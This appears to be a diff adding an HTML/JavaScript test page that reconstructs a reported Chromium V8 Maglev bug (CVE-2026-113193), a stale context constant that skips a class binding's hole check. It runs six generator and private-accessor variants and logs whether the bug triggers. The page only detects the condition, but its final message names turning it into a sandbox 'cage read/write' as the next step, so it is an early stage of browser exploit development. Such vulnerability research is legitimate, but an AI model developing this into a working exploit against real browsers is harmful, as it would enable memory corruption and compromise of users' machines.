@@ -1,0 +1,299 @@
+<!doctype html>
+<meta charset="utf-8" />
+<title>T14 — Maglev stale context constant (CVE-2026-113193)</title>
+<style>
+ body{margin:0;background:#0b0b0b;color:#0f0;font:15px monospace;padding:12px;white-space:pre-wrap}
+ .bad{color:#ff5555} .hi{color:#ffd54f} .dim{color:#8b949e} .ok{color:#81c784}
+</style>
+<pre id="out">RUNNING</pre>
+<script>
+"use strict";
+// T14 - reconstruction of CVE-2026-113193 / Chromium issue 559932543, from the
+// published description only. The issue itself is restricted, so THIS IS A
+// RECONSTRUCTION and a negative result disproves nothing. It is written to
+// report what it actually observes rather than to assert an outcome.
+//
+// What the description says, in order:
+//
+//  1. DeclarePrivateName() declares private accessor variables as requiring
+//     initialization while classifying them as *not reassigned after*
+//     initialization, so the class variable lands in ScopeInfo as kNotAssigned.
+//  2. If class_variable is kNotAssigned, Maglev caches uninitialized loads --
+//     which evaluate to the_hole -- in loaded_context_constants_, and reuses
+//     that stale the_hole after class evaluation has stored the constructor.
+//  3. The hole check is elided, so no ThrowReferenceErrorIfHole is emitted when
+//     the class variable is loaded before the constructor finishes initializing.
+//  4. Generator-backed class evaluation can suspend in a computed public member
+//     name BEFORE the private accessor's AccessorPair is created; the slot still
+//     holds its initial value at that moment.
+//  5. Class evaluation then stores the real AccessorPair into the same slot.
+//     Side-effect invalidation clears loaded_context_slots_ but deliberately
+//     preserves loaded_context_constants_, so the stale value survives.
+//
+// So the shape is: a hot closure reading the class binding from its context,
+// warmed up while the class is still in TDZ -- inside a window created by a
+// generator suspending in a computed member name -- and then asked again after
+// the class has finished evaluating.
+//
+// Detection is deliberately safe: we only compare identities. A stale value is
+// the_hole, so `hot() !== C` is enough, and we never dereference anything.
+
+const out = document.getElementById("out");
+const log = (s, cls) => {
+  const el = document.createElement("span");
+  if (cls) el.className = cls;
+  el.textContent = "\n" + s;
+  out.appendChild(el);
+};
+
+const WARM = (() => { const m = /[?&]w=(\d+)/.exec(location.search);
+  const v = m ? parseInt(m[1], 10) : 20000; return (v > 0 && v <= 500000) ? v : 20000; })();
+const ONLY = (() => { const m = /[?&]only=(\d+)/.exec(location.search); return m ? parseInt(m[1], 10) : 0; })();
+
+function describe(v) {
+  if (v === undefined) return "undefined";
+  if (v === null) return "null";
+  const t = typeof v;
+  if (t === "function") return "function " + (v.name || "(anon)");
+  if (t === "object") return "object" + (v.constructor ? " ctor=" + v.constructor.name : "");
+  try { return t + " " + String(v).slice(0, 40); } catch (e) { return t; }
+}
+
+// The decisive observation is not "did hot() return the right class afterwards"
+// but "what did the calls inside the TDZ window do".
+//
+//   * every call throws ReferenceError  -> the hole check is still present,
+//     i.e. the load was not constant-folded and the bug is not reachable here
+//   * any call returns without throwing -> the hole check was elided. A load of
+//     a class binding in TDZ is *defined* to throw, so silently returning a
+//     value is exactly the condition the issue describes.
+let WSTAT = { threw: 0, returned: 0, sample: null, firstErr: null };
+
+function warmUp(fn, n) {
+  WSTAT = { threw: 0, returned: 0, sample: null, firstErr: null };
+  for (let i = 0; i < n; i++) {
+    try {
+      const v = fn();
+      WSTAT.returned++;
+      if (WSTAT.sample === null) WSTAT.sample = describe(v);
+    } catch (e) {
+      WSTAT.threw++;
+      if (WSTAT.firstErr === null) {
+        WSTAT.firstErr = String((e && e.name) || "") + ": " +
+                        String((e && e.message) || e).slice(0, 60);
+      }
+    }
+  }
+  return WSTAT;
+}
+
+const VARIANTS = [
+  {
+    name: "A generator(key) + private getter",
+    tdz: true,
+    // class evaluation suspends inside a computed member name; the private
+    // accessor's AccessorPair has not been created yet at that point
+    fn: function (warm) {
+      let HOT = null, CREF = null;
+      function* factory() {
+        function hot() { return C; }
+        HOT = hot;
+        class C {
+          [yield "m"]() {}
+          get #p() { return 1; }
+          static self() { return C; }
+        }
+        CREF = C;
+      }
+      const g = factory();
+      g.next();                       // suspend inside the computed member name
+      warmUp(HOT, warm);
+      g.next("m");                    // finish class evaluation
+      return { hot: HOT, C: CREF };
+    }
+  },
+  {
+    name: "B generator(key) + private getter AND setter",
+    tdz: true,
+    fn: function (warm) {
+      let HOT = null, CREF = null;
+      function* factory() {
+        function hot() { return C; }
+        HOT = hot;
+        class C {
+          [yield "m"]() {}
+          get #p() { return 1; }
+          set #p(v) {}
+        }
+        CREF = C;
+      }
+      const g = factory();
+      g.next();
+      warmUp(HOT, warm);
+      g.next("m");
+      return { hot: HOT, C: CREF };
+    }
+  },
+  {
+    name: "C generator(key) + private METHOD (control: no accessor)",
+    tdz: true,
+    fn: function (warm) {
+      let HOT = null, CREF = null;
+      function* factory() {
+        function hot() { return C; }
+        HOT = hot;
+        class C {
+          [yield "m"]() {}
+          #p() { return 1; }
+          static self() { return C; }
+        }
+        CREF = C;
+      }
+      const g = factory();
+      g.next();
+      warmUp(HOT, warm);
+      g.next("m");
+      return { hot: HOT, C: CREF };
+    }
+  },
+  {
+    name: "D plain computed key + private getter (no generator)",
+    tdz: true,
+    fn: function (warm) {
+      let HOT = null, CREF = null;
+      function factory() {
+        function hot() { return C; }
+        HOT = hot;
+        class C {
+          [(function () {
+            warmUp(hot, warm);
+            return "m";
+          })()]() {}
+          get #p() { return 1; }
+          static self() { return C; }
+        }
+        CREF = C;
+      }
+      factory();
+      return { hot: HOT, C: CREF };
+    }
+  },
+  {
+    name: "E generator, warm AFTER resume (no TDZ window)",
+    tdz: false,
+    fn: function (warm) {
+      let HOT = null, CREF = null;
+      function* factory() {
+        function hot() { return C; }
+        HOT = hot;
+        class C {
+          [yield "m"]() {}
+          get #p() { return 1; }
+          static self() { return C; }
+        }
+        CREF = C;
+      }
+      const g = factory();
+      g.next();
+      g.next("m");                       // class fully evaluated first
+      warmUp(HOT, warm);
+      return { hot: HOT, C: CREF };
+    }
+  },
+  {
+    name: "F generator + private getter, warm via a second closure",
+    tdz: true,
+    fn: function (warm) {
+      let HOT = null, CREF = null, SEEN = [];
+      function* factory() {
+        function hot() { return C; }
+        function peek() { return C.name; }
+        HOT = hot;
+        class C {
+          [yield "m"]() {}
+          get #p() { return 1; }
+          static self() { return C; }
+        }
+        CREF = C;
+        SEEN.push(peek());
+      }
+      const g = factory();
+      g.next();
+      warmUp(HOT, warm);
+      g.next("m");
+      return { hot: HOT, C: CREF, seen: SEEN };
+    }
+  }
+];
+
+log("T14 - CVE-2026-113193 reconstruction (Maglev stale kNotAssigned context constant)");
+log("warm-up per variant : " + WARM + "(calls made while the class binding is in TDZ)");
+log("NOTE: reconstruction from the issue description; a negative proves nothing.", "dim");
+log("");
+
+let anyFired = "";
+
+for (let vi = 0; vi < VARIANTS.length; vi++) {
+  if (ONLY && (vi + 1) !== ONLY) continue;
+  const V = VARIANTS[vi];
+  log("");
+  log("variant " + (vi + 1) + ": " + V.name);
+
+  let hot = null, C = null, extra = null, err = null;
+  try {
+    const r = V.fn(WARM);
+    hot = r && r.hot; C = r && r.C; extra = r && r.seen;
+  } catch (e) {
+    err = String((e && e.message) || e).slice(0, 120);
+  }
+  if (err) { log("  threw during setup: " + err, "bad"); continue; }
+  if (typeof hot !== "function" || typeof C !== "function") {
+    log("  setup incomplete: hot=" + describe(hot) + "  C=" + describe(C), "bad");
+    continue;
+  }
+
+  let after, afterErr = null;
+  try { after = hot(); } catch (e) { afterErr = String((e && e.message) || e).slice(0, 120); }
+
+  if (afterErr) {
+    log("  hot() after evaluation threw: " + afterErr, "bad");
+    continue;
+  }
+
+  log("  TDZ window   : " + WSTAT.returned + " returned, " + WSTAT.threw + " threw" +
+      (WSTAT.firstErr ? ("  (first: " + WSTAT.firstErr + ")") : ""));
+  if (WSTAT.sample) log("  sample return: " + WSTAT.sample);
+  if (V.tdz && WSTAT.returned > 0) {
+    log("  >>> the hole check was ELIDED: a class binding in TDZ returned a value", "hi");
+    anyFired = V.name + " (hole-check elision while in TDZ)";
+  } else if (V.tdz) {
+    log("  hole check present: every TDZ load threw, so the load was not folded", "dim");
+  } else {
+    log("  (control: no TDZ window in this variant, elision check not applicable)", "dim");
+  }  const same = (after === C);
+  log("  C            : " + describe(C));
+  log("  hot() after  : " + describe(after));
+  log("  identical    : " + same, same ? "ok" : "bad");
+  if (extra) log("  peek() seen  : " + JSON.stringify(extra));
+
+  if (!same) {
+    anyFired = V.name;
+    log("  >>> STALE CONSTANT: hot() did not return the class it closes over", "hi");
+    log("  >>> this is the the_hole-cached-as-constant condition", "hi");
+  }
+}
+
+log("");
+if (anyFired) {
+  log("RESULT: STALE CONTEXT CONSTANT OBSERVED", "hi");
+  log("  variant: " + anyFired, "hi");
+  log("  CVE-2026-113193 root cause reproduced. Next step is turning the stale", "hi");
+  log("  the_hole into the reported cage read/write.", "hi");
+} else {
+  log("RESULT: no stale constant observed");
+  log("  every hot() returned exactly the class it closes over, i.e. the load was", "dim");
+  log("  either not constant-folded or correctly invalidated.", "dim");
+  log("  This is a RECONSTRUCTION - it may simply not match the real trigger.", "dim");
+  log("  Try ?w=200000 for a much longer TDZ window before drawing conclusions.", "dim");
+}
+</script>
